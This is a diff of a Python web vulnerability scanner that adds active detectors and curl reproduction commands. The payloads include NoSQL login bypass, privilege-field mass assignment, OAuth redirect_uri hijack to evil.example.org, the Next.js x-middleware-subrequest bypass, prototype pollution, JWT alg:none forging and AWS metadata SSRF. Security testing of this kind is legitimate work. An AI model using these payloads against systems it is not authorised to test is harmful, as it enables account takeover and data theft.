@@ -293,7 +293,7 @@ except ImportError:
     console = _C()
 
 # ── Constants ─────────────────────────────────────────────────────────────────
-VERSION  = "5.5.2"
+VERSION  = "5.6.0"
 TIMEOUT  = 12
 UA = "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36"
 BROWSER_HEADERS = {
@@ -621,10 +621,15 @@ CLOUD_METADATA_TARGETS = {
     "GCP (alt host)": "http://169.254.169.254/computeMetadata/v1/",
     "Packet/Equinix": "http://metadata.packet.net/metadata",
 }
-# GCP/Alibaba/Azure IMDS want a header — surface it in the manual recipe.
+# AWS IMDSv2 (token-protected) — a two-step flow that a header-capable SSRF sink
+# (full-request / gopher) can reach; a plain URL-param SSRF usually cannot, so we
+# surface it in the manual recipe rather than auto-claiming it.
+CLOUD_METADATA_TARGETS["AWS IMDSv2 token"] = "http://169.254.169.254/latest/api/token"
+# GCP/Alibaba/Azure IMDS (and AWS IMDSv2) want a header — surface it in the recipe.
 CLOUD_METADATA_HEADERS = {
-    "GCP":   "Metadata-Flavor: Google",
-    "Azure": "Metadata: true",
+    "GCP":          "Metadata-Flavor: Google",
+    "Azure":        "Metadata: true",
+    "AWS IMDSv2":   "X-aws-ec2-metadata-token-ttl-seconds: 21600  (PUT /latest/api/token → then X-aws-ec2-metadata-token: <token>)",
 }
 
 # ── SSRF localhost / scheme bypass payloads (generalised from SSRFmap) ─────────
@@ -881,12 +886,11 @@ def http_get(url: str, headers: dict = None, follow: bool = True, timeout: int =
         try:
             if HAS_HTTPX:
                 client = _get_client()
-                if method == "POST":
-                    r = client.post(url, headers=h, timeout=timeout,
-                                    follow_redirects=follow, content=body)
-                else:
-                    r = client.request(method, url, headers=h, timeout=timeout,
-                                       follow_redirects=follow)
+                # Send the body on ANY method that carries one (POST/PUT/PATCH/DELETE),
+                # not just POST — mass-assignment needs PATCH/PUT bodies.
+                r = client.request(method, url, headers=h, timeout=timeout,
+                                   follow_redirects=follow,
+                                   content=body if body is not None else None)
                 return r.status_code, dict(r.headers), r.content
             else:
                 import urllib.request as ur, urllib.error as ue, ssl as _ssl
@@ -1401,48 +1405,93 @@ def detect_ssti(base_url: str) -> list:
     return findings
 
 # ── NEW: Prototype Pollution detection ────────────────────────────────────────
+def _json_indent_width(body: bytes) -> int:
+    """First indentation-step width (in spaces) of a JSON body; 0 if minified,
+    -1 if undecodable. The oracle for the Express 'json spaces' PP gadget."""
+    try:
+        txt = body[:8000].decode("utf-8", "replace")
+    except Exception:
+        return -1
+    m = re.search(r'[{\[][ \t]*\r?\n( +)\S', txt)   # leading spaces of the first child line
+    return len(m.group(1)) if m else 0
+
+
 def detect_prototype_pollution(base_url: str) -> list:
-    """
-    Test query params for client-side prototype pollution via
-    __proto__[testprop]=1 and constructor[prototype][testprop]=1.
-    Looks for property reflection in JSON responses.
+    """Server-side prototype pollution — no High on mere reflection.
+
+    Tier 1 — CONFIRMED (High, --active only): the Express `json spaces` gadget.
+      Baseline the endpoint's JSON indentation, pollute Object.prototype with a
+      distinctive indent width via `?__proto__[json spaces]=N`, then re-fetch the
+      CLEAN url. If the whole app's JSON is now indented by exactly N where it was
+      not before, the prototype was polluted process-wide — near-zero FP (a
+      specific indent width appearing only after the pollution request cannot
+      happen by chance). Side-effectful (persists until the worker restarts), so
+      it is gated behind --active and authorised targets only.
+    Tier 2 — LEAD (Low): the key is merely echoed in a JSON body. Usually just
+      parameter echo, NOT pollution; reported Low with how to confirm.
+    Tier 3 — LEAD (Low): a known-vulnerable client-side lib is present.
     """
     findings = []
-    payloads = [
-        ("__proto__[bountytest]", "1"),
-        ("constructor[prototype][bountytest]", "1"),
-        ("__proto__.bountytest", "1"),
-    ]
+    active = bool(HTTP_CFG.get("active"))
 
-    for key, val in payloads:
-        probe = f"{base_url}{'&' if '?' in base_url else '?'}{key}={val}"
+    # ── Tier 1: confirmed behavioural oracle (Express 'json spaces') ──────────
+    if active:
         try:
-            st, h, b = http_get(probe, timeout=8)
-            h = norm_headers(h)
-            ct = h.get("content-type","")
-            response_text = b.decode("utf-8","replace")
-
-            # Look for reflection in JSON response
-            if "application/json" in ct and "bountytest" in response_text:
-                findings.append({
-                    "severity": "High",
-                    "category": "prototype-pollution",
-                    "title": f"Prototype Pollution — server-side reflection via '{key}'",
-                    "url": probe,
-                    "evidence": f"'bountytest' key reflected in JSON response",
-                    "command": f'curl -s "{probe}"',
-                    "remediation": "Sanitize query parameter keys; use Object.freeze(Object.prototype); implement schema validation",
-                })
-                return findings
-
+            _, b_h, b_body = http_get(base_url, timeout=8)
+            if "json" in norm_headers(b_h).get("content-type", ""):
+                base_w  = _json_indent_width(b_body)
+                probe_w = 7 if base_w != 7 else 9           # distinctive, != baseline
+                gadget  = f"{base_url}{'&' if '?' in base_url else '?'}__proto__[json spaces]={probe_w}"
+                http_get(gadget, timeout=8)                 # pollute Object.prototype
+                _, c_h, c_body = http_get(base_url, timeout=8)   # re-fetch CLEAN url
+                if "json" in norm_headers(c_h).get("content-type", ""):
+                    new_w = _json_indent_width(c_body)
+                    if new_w == probe_w and base_w != probe_w:
+                        findings.append({
+                            "severity": "High",
+                            "category": "prototype-pollution",
+                            "title": "Server-side Prototype Pollution — confirmed (Express 'json spaces' gadget)",
+                            "url": base_url,
+                            "evidence": (f"Clean-response JSON indentation changed {base_w}→{new_w} spaces after "
+                                         f"polluting Object.prototype['json spaces']={probe_w} on a PRIOR request "
+                                         f"— the prototype is polluted process-wide."),
+                            "command": (f'curl -s "{gadget}" >/dev/null && '
+                                        f'curl -s "{base_url}" | head -c 200   # now indented by {probe_w}'),
+                            "remediation": ("Object.freeze(Object.prototype); reject __proto__/constructor/prototype "
+                                            "keys in query/body parsing; upgrade qs/body-parser and Express."),
+                        })
+                        return findings
         except Exception:
             pass
 
-    # Static check: does the page load client-side JS frameworks known to be vulnerable?
+    # ── Tier 2: reflection LEAD (Low — usually param echo, not pollution) ─────
+    for key, val in (("__proto__[bountytest]", "1"),
+                     ("constructor[prototype][bountytest]", "1"),
+                     ("__proto__.bountytest", "1")):
+        probe = f"{base_url}{'&' if '?' in base_url else '?'}{key}={val}"
+        try:
+            _, h, b = http_get(probe, timeout=8)
+            if "application/json" in norm_headers(h).get("content-type","") \
+                    and "bountytest" in b.decode("utf-8","replace"):
+                findings.append({
+                    "severity": "Low",
+                    "category": "prototype-pollution",
+                    "title": f"Prototype-pollution LEAD — key '{key}' echoed in JSON (likely param echo, NOT pollution)",
+                    "url": probe,
+                    "evidence": ("'bountytest' appears in the JSON response — MOST OFTEN just the server echoing "
+                                 "the param key (an error/debug body), not real pollution. Confirm behaviourally: "
+                                 "re-run with --active for the 'json spaces' oracle, or test a reflected-config change."),
+                    "command": f'curl -s "{probe}"',
+                    "remediation": "Reject __proto__/constructor/prototype keys; Object.freeze(Object.prototype); schema-validate input.",
+                })
+                return findings
+        except Exception:
+            pass
+
+    # ── Tier 3: vulnerable client-side lib present (Low) ──────────────────────
     try:
         _, _, body = http_get(base_url, timeout=8)
-        text = body.decode("utf-8","replace")
-        if any(lib in text for lib in ["lodash", "jquery", "prototype.js", "mootools"]):
+        if any(lib in body.decode("utf-8","replace") for lib in ["lodash", "jquery", "prototype.js", "mootools"]):
             findings.append({
                 "severity": "Low",
                 "category": "prototype-pollution",
@@ -2053,11 +2102,16 @@ def deep_ssrf_param(url: str, param: str, oob: str, active: bool) -> Optional[di
             http_get(_set_param(url, param, cb), timeout=10)
         except Exception:
             pass
-        return {"severity": "High", "category": "ssrf",
-                "title": f"SSRF probe dispatched on '{param}' — check OOB listener",
+        # A dispatched OOB probe is NOT a finding until the listener fires — the
+        # tool cannot poll interactsh/Collaborator itself, so this is Info, not
+        # High. (v5.5.1 made detect_ssrf_params emit the same notice as Info;
+        # this keeps the two consistent and stops a High-count inflation storm.)
+        return {"severity": "Info", "category": "ssrf",
+                "title": f"SSRF probe dispatched on '{param}' — CONFIRM on OOB listener",
                 "url": _set_param(url, param, cb),
                 "detail": f"Injected OOB callback into '{param}'. A hit on {oob} for token {marker} "
-                          "CONFIRMS SSRF; no hit = not confirmed (not a finding on its own).",
+                          "CONFIRMS SSRF and makes this High/Critical; no hit = NOT a finding. "
+                          "Unconfirmed until the listener fires.",
                 "command": f'curl -s "{_set_param(url, param, cb)}"   # watch interactsh/Collaborator for {marker}',
                 "remediation": "Allowlist outbound hosts; block RFC1918 + 169.254.169.254; disable unused URL schemes."}
     return None
@@ -2232,9 +2286,17 @@ def audit_jwt_token(token: str, source_url: str) -> list:
         payload = json.loads(base64.urlsafe_b64decode(payload_b64).decode("utf-8","replace"))
         alg = str(header.get("alg","")).lower()
         if alg == "none":
-            findings.append({"severity":"Critical","category":"jwt","type":"jwt",
-                "title":"JWT alg:none — signature bypass",
-                "url":source_url,"detail":"alg:none accepted","command":f'# Strip signature from JWT and set alg to none',"remediation":"Reject alg:none JWTs"})
+            # The header SAYS alg:none, but we have only harvested the token — we
+            # have NOT proven the server accepts a stripped-signature token. Claim
+            # a High lead, not a Critical "accepted", until that replay is done.
+            findings.append({"severity":"High","category":"jwt","type":"jwt",
+                "title":"JWT uses alg:none — test signature-stripping bypass (UNCONFIRMED)",
+                "url":source_url,
+                "detail":"Harvested token's header declares alg:none. CONFIRM the server accepts a "
+                         "re-signed alg:none token (strip the signature, keep the trailing dot) and "
+                         "treats it as valid — only then is this a Critical auth bypass. Not verified here.",
+                "command":"# python: base64url(header{alg:none}) + '.' + base64url(payload) + '.'  then replay; 200/authed = bypass",
+                "remediation":"Reject alg:none JWTs; pin the expected algorithm server-side."})
         elif alg.startswith("hs"):
             findings.append({"severity":"Info","category":"jwt","type":"jwt",
                 "title":f"JWT uses symmetric HMAC ({alg.upper()})",
@@ -2257,8 +2319,11 @@ def audit_jwt_token(token: str, source_url: str) -> list:
                 "remediation":"Treat kid as an opaque allow-listed id; never use it in a path or query."})
         for hdr_key, label in (("jku","jku"),("x5u","x5u")):
             if header.get(hdr_key):
-                findings.append({"severity":"High","category":"jwt","type":"jwt",
-                    "title":f"JWT '{label}' header set — remote key / SSRF injection surface",
+                # Presence of jku/x5u is a LEAD, not a confirmed forge/SSRF — many
+                # OIDC deployments set it legitimately. Low until an attacker-hosted
+                # JWKS is actually accepted (which this tool does not attempt).
+                findings.append({"severity":"Low","category":"jwt","type":"jwt",
+                    "title":f"JWT '{label}' header set — test remote-key / SSRF forge (UNCONFIRMED)",
                     "url":source_url,"detail":f"{label}={header.get(hdr_key)!r}. If the server fetches this URL for the verification key, point it at an attacker-hosted JWKS to forge any token.",
                     "command":f"# host your own JWKS, set {label} to it, re-sign; also test SSRF to internal hosts",
                     "remediation":f"Remove {label} support or allow-list a single trusted key URL."})
@@ -3850,6 +3915,450 @@ JS_LIB_VERSION_PATTERNS = {
                   "ReDoS / path traversal (CVE-2022-24785 / 2022-31129), fixed in 2.29.4"),
 }
 
+def detect_web_cache_deception(base_url: str) -> list:
+    """Web Cache Deception — a dynamic page served (and cached) under a static-
+    looking URL, so a shared cache can store one user's page and hand it to others.
+
+    FP-hardened (the hard part is the SPA catch-all that returns index.html for
+    everything — the same family of bug the v5.5.1 cleanup fought):
+      • establish a CATCH-ALL signature from a random non-existent path; if the
+        page or its variant matches it, bail (it's just the SPA fallback);
+      • the static-suffix variant must return the SAME dynamic body as the real
+        page (proving the suffix was IGNORED / path-confused), not a real asset/404;
+      • the variant must be CACHEABLE (Cache-Control public|max-age>0 & not
+        no-store/private, or an Age / CDN cache-status header), and we re-fetch to
+        catch a cache HIT. Read-only GETs, so this is not an intrusive probe.
+    Severity stays Medium — the exploit needs an authenticated page to cache
+    per-user data; this flags the cacheable path-confusion and tells you to confirm.
+    """
+    findings = []
+    root = base_url.rstrip("/")
+    try:
+        _, _, catchall = http_get(f"{root}/{_rand_marker('zz')}doesnotexist", follow=False, timeout=8)
+    except Exception:
+        catchall = b""
+    catch_sig = _norm_body(catchall) if catchall else None
+    try:
+        st, _h, body = http_get(base_url, follow=False, timeout=8)
+    except Exception:
+        return findings
+    if st != 200 or not body or len(body) < 200:
+        return findings
+    page_sig = _norm_body(body)
+    if catch_sig and page_sig == catch_sig:
+        return findings                       # the base path is itself the catch-all
+
+    marker = _rand_marker("wcd")
+    variants = [f"{root}/{marker}.css", f"{root}/{marker}.js",
+                f"{root};{marker}.css", f"{root}/%2e%2e/{marker}.css"]
+    for v in variants:
+        try:
+            vst, vh, vbody = http_get(v, follow=False, timeout=8)
+        except Exception:
+            continue
+        if vst != 200 or not vbody:
+            continue
+        vsig = _norm_body(vbody)
+        if vsig != page_sig:
+            continue                          # suffix NOT ignored → real asset/404, no confusion
+        if catch_sig and vsig == catch_sig:
+            continue                          # SPA catch-all, not WCD
+        vhh = norm_headers(vh)
+        cc  = (vhh.get("cache-control", "") or "").lower()
+        cdn = (vhh.get("cf-cache-status", "") or vhh.get("x-cache", "") or vhh.get("x-drupal-cache", "")).lower()
+        age = vhh.get("age")
+        cacheable  = ("public" in cc or re.search(r"max-age=([1-9]\d*)", cc)) and \
+                     "no-store" not in cc and "private" not in cc
+        cdn_cached = any(x in cdn for x in ("hit", "miss", "expired", "dynamic")) or age is not None
+        if not (cacheable or cdn_cached):
+            continue
+        proof = ""
+        try:
+            _, vh2, _ = http_get(v, follow=False, timeout=8)
+            cf2 = (norm_headers(vh2).get("cf-cache-status", "") or norm_headers(vh2).get("x-cache", "")).lower()
+            if "hit" in cf2:
+                proof = f" Re-fetch returned cache {cf2.upper()} (served from the shared cache)."
+        except Exception:
+            pass
+        findings.append({
+            "severity": "Medium",
+            "category": "cache-deception",
+            "title": "Web Cache Deception — dynamic page served & cacheable under a static-extension URL",
+            "url": v,
+            "evidence": (f"'{v}' returns the SAME dynamic body as {base_url} (the static suffix was ignored / "
+                         f"path-confused), and the response is cacheable "
+                         f"(Cache-Control:'{cc or '-'}' cf/x-cache:'{cdn or '-'}' age:{age}).{proof} "
+                         f"A shared cache can store an authenticated user's page under this URL and serve it to "
+                         f"others. A random non-existent path was used to rule out the SPA catch-all."),
+            "command": (f'curl -si "{v}" | grep -iE "cache-control|cf-cache-status|x-cache|age"   # then diff body vs '
+                        f'{base_url}'),
+            "remediation": ("Cache by full normalised path + content-type, not by extension; set Cache-Control: "
+                            "private/no-store on authenticated responses; make the origin 404 unknown static suffixes."),
+        })
+        return findings
+    return findings
+
+
+_AUTH_BODY_RE = re.compile(r'"(access_?token|id_?token|refresh_?token|jwt|token|session)"\s*:\s*"[^"]{8,}"', re.I)
+
+
+def _auth_artifacts(status: int, hdrs: dict, body: bytes) -> set:
+    """Signals that a login SUCCEEDED: a fresh session Set-Cookie, a token in the
+    body, or a redirect into the app. Empty set = not authenticated.
+
+    A CSRF/XSRF cookie does NOT count — those are set on every page (Django/Rails/
+    Laravel), so counting them would make the oracle useless on those stacks."""
+    sig = set()
+    h = norm_headers(hdrs)
+    sc = (h.get("set-cookie", "") or "")
+    low = sc.lower()
+    # a session-ish cookie NAME with a real value, that is not a csrf token and not
+    # an expiry/deletion of the cookie.
+    m = re.search(r"\b(jsessionid|phpsessid|connect\.sid|session[_-]?id|session|sid|"
+                  r"auth[_-]?token|authtoken|access[_-]?token|refresh[_-]?token|jwt|"
+                  r"remember[_-]?me|_identity|laravel_session)\s*=\s*([^;,\s]{8,})", sc, re.I)
+    if m and "csrf" not in m.group(1).lower() and "xsrf" not in m.group(1).lower():
+        val = m.group(2).lower()
+        if val not in ("deleted", "null", "") and "max-age=0" not in low and "01 jan 1970" not in low:
+            sig.add("set-cookie")
+    if _AUTH_BODY_RE.search((body[:4000] or b"").decode("utf-8", "replace")):
+        sig.add("token-in-body")
+    loc = (h.get("location", "") or "").lower()
+    if status in (301, 302, 303, 307, 308) and any(k in loc for k in
+            ("dashboard", "home", "account", "/app", "profile", "/me", "welcome", "overview")):
+        sig.add("redirect-to-app")
+    return sig
+
+
+_NOSQLI_LOGIN_FIELDS = [("email", "password"), ("username", "password"),
+                        ("user", "pass"), ("login", "password"), ("username", "passwd")]
+
+
+def detect_nosqli_auth_bypass(login_url: str) -> list:
+    """NoSQL operator-injection auth bypass on a JSON login endpoint.
+
+    Confirmed by an auth-STATE change with a negative control:
+      • invalid-credential baseline must NOT authenticate;
+      • an operator payload ({"$ne":null}/{"$gt":""}) MUST produce a login artifact
+        (session cookie / token / app redirect);
+      • a $eq-to-garbage control must NOT authenticate (else the endpoint accepts
+        anything and we abort — no false "bypass").
+    Intrusive (real login attempts) → --active only.
+    """
+    findings = []
+    if not bool(HTTP_CFG.get("active")):
+        return findings
+    hdr = {"Content-Type": "application/json"}
+    rnd = _rand_marker("nq")
+    for uf, pf in _NOSQLI_LOGIN_FIELDS:
+        try:
+            bst, bh, bb = http_get(login_url, headers=hdr, follow=False, timeout=8,
+                                   method="POST", body=json.dumps({uf: f"{rnd}@no.invalid", pf: rnd}))
+        except Exception:
+            continue
+        if bst in (404, 405):
+            return findings                      # not a login endpoint at all
+        if bst >= 500 or bst == 415:
+            continue                             # wrong body shape for this combo
+        if _auth_artifacts(bst, bh, bb):
+            return findings                      # garbage creds already "log in" → no usable oracle
+        for payload_val in ('{"$ne": null}', '{"$gt": ""}'):
+            inj = f'{{"{uf}": "admin", "{pf}": {payload_val}}}'
+            try:
+                ist, ih, ib = http_get(login_url, headers=hdr, follow=False, timeout=8,
+                                       method="POST", body=inj)
+            except Exception:
+                continue
+            art = _auth_artifacts(ist, ih, ib)
+            if not art:
+                continue
+            ctrl = f'{{"{uf}": "admin", "{pf}": {{"$eq": "{rnd}wrong"}}}}'
+            try:
+                cst, ch, cb = http_get(login_url, headers=hdr, follow=False, timeout=8,
+                                       method="POST", body=ctrl)
+            except Exception:
+                cst, ch, cb = 0, {}, b""
+            if _auth_artifacts(cst, ch, cb):
+                return findings                  # control also authenticates → flaky, not a bypass
+            findings.append({
+                "severity": "Critical",
+                "category": "nosqli",
+                "title": f"NoSQL auth bypass ('{uf}'/'{pf}') — operator injection logs in with no password",
+                "url": login_url,
+                "evidence": (f"POST {{{uf!r}:'admin', {pf!r}:{payload_val}}} returns a login artifact "
+                             f"({', '.join(sorted(art))}); the invalid-credential baseline and a $eq-to-garbage "
+                             f"control do NOT. The password comparison is operator-injectable (MongoDB-style)."),
+                "command": f"curl -si '{login_url}' -H 'Content-Type: application/json' -d '{inj}'",
+                "remediation": ("Cast credentials to string before the query; reject object/operator values; use an "
+                                "ODM/driver setting that blocks query operators in user input ($ne/$gt/$regex)."),
+            })
+            return findings
+    return findings
+
+
+_MASS_ASSIGN_FIELDS = {"role": "admin", "is_admin": True, "isAdmin": True, "admin": True,
+                       "is_staff": True, "verified": True, "email_verified": True,
+                       "plan": "enterprise", "account_type": "admin", "privilege": "admin"}
+
+
+def detect_mass_assignment(url: str) -> list:
+    """Mass assignment / auto-binding, confirmed with the low-privilege identity.
+
+    read baseline → write privileged fields the UI never sends → re-read; fire
+    ONLY if a privilege field actually CHANGED to the injected value (before !=
+    after == injected). Needs --cookie-lowpriv and --active (it writes to YOUR
+    own low-priv test account, never another user's).
+    """
+    findings = []
+    low = HTTP_CFG.get("lowpriv_headers") or {}
+    if not (bool(HTTP_CFG.get("active")) and low):
+        return findings
+    try:
+        bst, bh, bb = http_get(url, headers=low, follow=False, timeout=8)
+    except Exception:
+        return findings
+    if bst != 200 or "json" not in norm_headers(bh).get("content-type", ""):
+        return findings
+    try:
+        before = json.loads(bb.decode("utf-8", "replace"))
+    except Exception:
+        return findings
+    if not isinstance(before, dict):
+        return findings
+    flat_before = {str(k).lower(): v for k, v in before.items()}
+    inject = {k: v for k, v in _MASS_ASSIGN_FIELDS.items()
+              if k.lower() in flat_before and str(flat_before[k.lower()]).lower() != str(v).lower()}
+    if not inject:
+        return findings                          # nothing privileged to flip → no probe
+    hdr = dict(low); hdr["Content-Type"] = "application/json"
+    used = None
+    for method in ("PATCH", "PUT", "POST"):
+        try:
+            wst, _wh, _wb = http_get(url, headers=hdr, follow=False, timeout=8,
+                                     method=method, body=json.dumps(inject))
+        except Exception:
+            continue
+        if wst in (200, 201, 202, 204):
+            used = method
+            break
+    if not used:
+        return findings
+    try:
+        _, _ah, ab = http_get(url, headers=low, follow=False, timeout=8)
+        after = json.loads(ab.decode("utf-8", "replace"))
+    except Exception:
+        return findings
+    flat_after = {str(k).lower(): v for k, v in after.items()} if isinstance(after, dict) else {}
+    stuck = [f"{k}={v}" for k, v in inject.items()
+             if str(flat_after.get(k.lower())).lower() == str(v).lower()
+             and str(flat_before.get(k.lower())).lower() != str(v).lower()]
+    if not stuck:
+        return findings
+    findings.append({
+        "severity": "High",
+        "category": "mass-assignment",
+        "url": url,
+        "title": "Mass assignment — client set a privileged field the UI never exposes",
+        "evidence": (f"As the low-priv identity, a {used} with {json.dumps(inject)} changed privileged "
+                     f"field(s) {', '.join(stuck)} on re-read (different before the write). The server bound "
+                     f"attacker-controlled keys straight onto the model."),
+        "command": (f"curl -si '{url}' -X {used} -H 'Content-Type: application/json' -b '<LOWPRIV_COOKIE>' "
+                    f"-d '{json.dumps(inject)}'   # then GET {url} and confirm the field stuck"),
+        "remediation": "Allow-list writable fields (explicit DTO / strong params); never bind request keys to the model.",
+    })
+    return findings
+
+
+def detect_oauth_redirect_uri(authorize_url: str) -> list:
+    """OAuth/OIDC redirect_uri validation bypass — confirmed only when the
+    authorize endpoint REDIRECTS to an attacker-controlled host (exact netloc
+    match), i.e. it accepted a foreign redirect_uri. High if the hop already
+    carries code/token, else Medium (delivers the victim's code with a session)."""
+    findings = []
+    from urllib.parse import urlsplit, parse_qs, urlencode
+    parts = urlsplit(authorize_url)
+    ql = {k.lower(): v for k, v in parse_qs(parts.query).items()}
+    if "redirect_uri" not in ql or not ({"response_type", "client_id"} & set(ql)):
+        return findings
+    host = parts.netloc
+    evil = "evil.example.org"
+    variants = {
+        "foreign-host":   f"https://{evil}/cb",
+        "subdomain-trick": f"https://{host}.{evil}/cb",
+        "userinfo-trick": f"https://{host}@{evil}/cb",
+        "path-traversal": f"https://{host}/callback/..@{evil}/cb",
+    }
+
+    def _sub(new_ru):
+        q = {k: list(v) for k, v in parse_qs(parts.query).items()}
+        for k in list(q):
+            if k.lower() == "redirect_uri":
+                q[k] = [new_ru]
+        return parts._replace(query=urlencode(q, doseq=True)).geturl()
+
+    for label, ru in variants.items():
+        turl = _sub(ru)
+        try:
+            st, h, _b = http_get(turl, follow=False, timeout=8)
+        except Exception:
+            continue
+        loc = norm_headers(h).get("location", "") or ""
+        if st in (301, 302, 303, 307, 308) and urlsplit(loc).netloc.lower() == evil:
+            carries = any(x in loc.lower() for x in ("code=", "access_token=", "id_token=", "token="))
+            findings.append({
+                "severity": "High" if carries else "Medium",
+                "category": "oauth-redirect",
+                "url": turl,
+                "title": f"OAuth redirect_uri not validated ({label}) — auth response sent to attacker host",
+                "evidence": (f"The authorize endpoint 302→ {loc[:160]} — the Location host is attacker-controlled. "
+                             + ("The hop CARRIES the auth code/token → direct account takeover."
+                                if carries else
+                                "No code on this unauthenticated hop; with a logged-in victim it delivers the code.")),
+                "command": f"curl -si '{turl}'   # Location host = {evil}",
+                "remediation": ("Exact-match redirect_uri against a per-client allow-list — no substring / prefix / "
+                                "suffix / path-relative matching; ignore userinfo (@) authority."),
+            })
+            return findings
+    return findings
+
+
+_ASPNET_AXD = [
+    ("/trace.axd", ("application trace", "trace information", "requests to this application", "microsoft .net")),
+    ("/elmah.axd", ("error log for", "elmah", "powered by elmah")),
+]
+
+
+def detect_aspnet_surface(base_url: str) -> list:
+    """ASP.NET diagnostics / ViewState surface — confirmed by page SIGNATURE, not
+    bare status. trace.axd / elmah.axd leak real users' requests, cookies and
+    stack traces (High). __VIEWSTATE presence is a MAC-less-deserialization LEAD
+    (Low — must be tested by hand with ysoserial.net)."""
+    findings = []
+    root = base_url.rstrip("/")
+    for path, sigs in _ASPNET_AXD:
+        try:
+            st, _h, b = http_get(root + path, follow=False, timeout=8)
+        except Exception:
+            continue
+        if st != 200:
+            continue
+        txt = (b[:6000] or b"").decode("utf-8", "replace").lower()
+        if any(s in txt for s in sigs) and not _ERROR_BODY_RE.search(txt):
+            is_elmah = "elmah" in path
+            findings.append({
+                "severity": "High",
+                "category": "aspnet",
+                "url": root + path,
+                "title": f"ASP.NET diagnostics exposed — {path} ({'ELMAH error log' if is_elmah else 'trace viewer'})",
+                "evidence": (f"{path} returns the characteristic {'ELMAH' if is_elmah else 'ASP.NET trace'} page "
+                             f"(signature matched, not a 404) — it discloses real users' requests, headers, "
+                             f"cookies and stack traces."),
+                "command": f'curl -si "{root + path}"',
+                "remediation": "Set <trace enabled=\"false\"/>; remove/ACL ELMAH; deny *.axd at the edge.",
+            })
+    try:
+        _, _h, b = http_get(base_url, follow=False, timeout=8)
+        txt = (b[:20000] or b"").decode("utf-8", "replace")
+        if "__VIEWSTATE" in txt:
+            findings.append({
+                "severity": "Low",
+                "category": "aspnet",
+                "url": base_url,
+                "title": "ASP.NET __VIEWSTATE present — test for MAC-less ViewState deserialization (UNCONFIRMED)",
+                "evidence": ("__VIEWSTATE found in the page. If ViewState MAC is disabled or the machineKey leaks, "
+                             "a tampered ViewState deserialises on the server → RCE. Not confirmed here — verify by "
+                             "tampering with a known-bad ViewState and watching for a 500/deserialisation error."),
+                "command": "# ysoserial.net -p ViewState -g TypeConfuseDelegate ... then replace __VIEWSTATE; 500/RCE = vuln",
+                "remediation": "Keep ViewState MAC enabled; protect machineKey; ViewStateEncryptionMode=Always.",
+            })
+    except Exception:
+        pass
+    return findings
+
+
+# Next.js middleware auth-bypass payloads (CVE-2025-29927). The runtime splits
+# the internal x-middleware-subrequest header on ':' and, once the recursion
+# depth hits MAX_RECURSION_DEPTH (5), SKIPS middleware entirely — bypassing any
+# auth / redirect / rewrite it enforces. Which literal path matches depends on
+# the router + src/ layout + version, so we try the known set.
+_NEXT_MW_PAYLOADS = [
+    "middleware",
+    "src/middleware",
+    "middleware:middleware:middleware:middleware:middleware",
+    "src/middleware:src/middleware:src/middleware:src/middleware:src/middleware",
+    "pages/_middleware",
+    "pages/_middleware:pages/_middleware:pages/_middleware:pages/_middleware:pages/_middleware",
+]
+_NEXT_LOGIN_HINTS = ("login", "signin", "sign-in", "auth", "sso", "oauth", "account", "session")
+
+
+def detect_nextjs_middleware_bypass(url: str) -> list:
+    """CVE-2025-29927 — Next.js middleware auth bypass via x-middleware-subrequest.
+
+    Confirmed ONLY when a middleware-GATED response flips to a distinct 200 solely
+    because of the bypass header. Three guards keep it false-positive-free:
+      1. the baseline must actually be gated — a redirect to a login/auth path, or
+         a hard 401/403 (an already-200 page proves nothing);
+      2. the bypassed response must be a real, substantial 200 that is NOT itself a
+         login/denied page and differs from the baseline body;
+      3. a DECOY header value (not a real middleware path) must NOT bypass — if it
+         does, the endpoint is simply flaky, so we abort (no finding).
+    Intrusive by nature; gated behind --aggressive/--redteam at the call site.
+    """
+    findings = []
+    try:
+        base_status, base_hdrs, base_body = http_get(url, follow=False, timeout=8)
+    except Exception:
+        return findings
+    bh  = norm_headers(base_hdrs)
+    loc = (bh.get("location", "") or "").lower()
+    gated_redirect = base_status in (301, 302, 303, 307, 308) and any(h in loc for h in _NEXT_LOGIN_HINTS)
+    gated_block    = base_status in (401, 403)
+    if not (gated_redirect or gated_block):
+        return findings
+
+    def _bypassed(payload):
+        """Return the 200 body iff this header turns the gate into real content."""
+        try:
+            st, _h, body = http_get(url, headers={"x-middleware-subrequest": payload},
+                                    follow=False, timeout=8)
+        except Exception:
+            return None
+        if st != 200 or not body or len(body) < 200:
+            return None
+        if looks_like_access_denied(body[:4000].decode("utf-8", "replace")):
+            return None
+        if base_body and _norm_body(body) == _norm_body(base_body):
+            return None                      # identical to the gated page = not a bypass
+        return body
+
+    # Guard 3: a bogus value must NOT bypass. If it does, the endpoint is flaky.
+    if _bypassed("not-a-real-middleware-path-zzz") is not None:
+        return findings
+
+    for payload in _NEXT_MW_PAYLOADS:
+        body = _bypassed(payload)
+        if body is None:
+            continue
+        findings.append({
+            "severity": "High",
+            "category": "nextjs-mw-bypass",
+            "title": "Next.js middleware auth bypass (CVE-2025-29927) — x-middleware-subrequest",
+            "url": url,
+            "evidence": (f"Gated baseline ({base_status}"
+                         f"{' → ' + loc if gated_redirect else ''}) flips to a distinct 200 "
+                         f"({len(body)}B, non-login content) with "
+                         f"'x-middleware-subrequest: {payload}'. The middleware enforcing "
+                         f"auth/redirect on this route is skipped entirely. A decoy header value "
+                         f"did NOT bypass (control passed), so this is the header, not a flaky route."),
+            "command": f'curl -si -H "x-middleware-subrequest: {payload}" "{url}"',
+            "remediation": ("Upgrade Next.js to 15.2.3 / 14.2.25 / 13.5.9 / 12.3.5 (or later). Never rely on "
+                            "middleware alone for authorization — enforce it in the route handler / data layer too."),
+        })
+        break                                 # one confirmed bypass per URL is enough
+    return findings
+
+
 def _ver_tuple(v: str):
     return tuple(int(x) for x in v.split(".")[:3])
 
@@ -3950,6 +4459,11 @@ FRAMEWORK_MAP = {
     "rce":                 ("T1059 Command & Scripting",        "A03:2021 Injection",               "WSTG-INPV-12"),
     "nosqli":              ("T1190 Exploit Public-Facing App",  "A03:2021 Injection",               "WSTG-INPV-05"),
     "access-bypass":       ("T1190 Exploit Public-Facing App",  "A01:2021 Broken Access Control",   "WSTG-ATHZ-02"),
+    "nextjs-mw-bypass":    ("T1190 Exploit Public-Facing App",  "A01:2021 Broken Access Control",   "WSTG-ATHZ-02"),
+    "cache-deception":     ("T1190 Exploit Public-Facing App",  "A05:2021 Security Misconfig",      "WSTG-ATHZ-04"),
+    "mass-assignment":     ("T1190 Exploit Public-Facing App",  "A01:2021 Broken Access Control",   "WSTG-BUSL-03"),
